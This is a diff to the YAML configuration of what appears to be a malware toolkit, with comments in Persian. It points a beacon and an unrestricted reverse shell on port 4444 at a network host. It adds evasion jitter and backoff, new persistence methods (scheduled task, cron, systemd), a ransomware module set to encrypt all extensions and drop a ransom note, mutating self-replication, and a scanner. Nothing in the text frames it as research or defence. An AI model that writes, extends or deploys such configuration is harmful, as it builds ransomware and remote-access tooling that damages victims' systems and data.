@@ -10,14 +10,16 @@ modules:
 
   beacon:
     enabled: false
-    host: "127.0.01"
+    host: "192.168.40.136"
     port: 4444
     interval_sec: 5
     max_attempts: 3
+    jitter: 0.3           # ← جدید
+    backoff: 1.5          # ← جدید
 
   shell:
     enabled: true
-    host: "127.0.0.1"
+    host: "192.168.40.136"
     port: 4444
     allow_all_commands: true
     timeout: 60
@@ -29,13 +31,27 @@ modules:
       - registry_run
       - startup_folder
       - python_pth_hook
+      - scheduled_task
+      - cron_job
+      - systemd_service
 
   ransom:
     enabled: false
     target_subdir: "target"
     encrypt_key_path: "logs/key.bin"
+    extensions: null      # ← null = همه; یا لیست پسوند
+    max_size_mb: 100
+    create_note: true     # ← جدید
 
   replicate:
     enabled: false
     rounds: 3
     target_subdir: "target"
+    strategy: "generation"  # ← جدید: generation | flat
+    mutate: false           # ← جدید
+
+  scanner:
+    enabled: false
+    targets:
+      - "127.0.0.1"
+    ports: null
